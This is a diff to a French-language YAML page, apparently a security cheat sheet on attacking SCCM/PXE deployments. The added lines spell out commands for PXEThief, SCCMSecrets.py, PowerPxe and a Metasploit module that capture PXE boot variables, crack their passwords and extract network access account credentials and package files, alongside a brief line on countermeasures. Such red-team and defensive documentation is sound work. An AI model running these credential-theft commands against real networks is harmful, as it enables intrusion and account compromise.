@@ -30,6 +30,7 @@ sections:
       - "**Parade** : mot de passe PXE, secrets retirés des variables, compte NAA limité."
   - titre: Outils
     points:
-      - "`pxethief.py` (MWR / Christopher Panayi) — options 1 à 5, hashcat en compagnie"
-      - "`pxethiefy`, `SharpPXE`, `SCCMSecrets.py` (Synacktiv)"
-      - "Référence de conf : **Misconfiguration-Manager** (CRED-1)"
+
+      - "`python pxethief.py 1` (MWR-CyberSec/PXEThief) — écoute le DHCP PXE et récupère les variables ; options `2 <IP_DP>`, `3 <fichier_vars> <mdp>`, `5 <fichier_vars>` (hash pour hashcat), `6 <guid> <cert>`."
+      - "`python3 SCCMSecrets.py policies -mp http://mp01.domaine.lab -u 'pc01$' -p motdepasse -cn test` (Synacktiv, depuis un compte machine enregistré) ; `SCCMSecrets.py files -dp http://dp01.domaine.lab -u utilisateur -p motdepasse --extensions '.ps1,.xml'` pour les paquets."
+      - "`Import-Module PowerPxe ; Get-PXEcreds -InterfaceAlias Ethernet` (wavestone-cdt) ; Metasploit `auxiliary/admin/sccm/get_naa_credentials`. Référence de conf : **Misconfiguration-Manager** (CRED-1)."
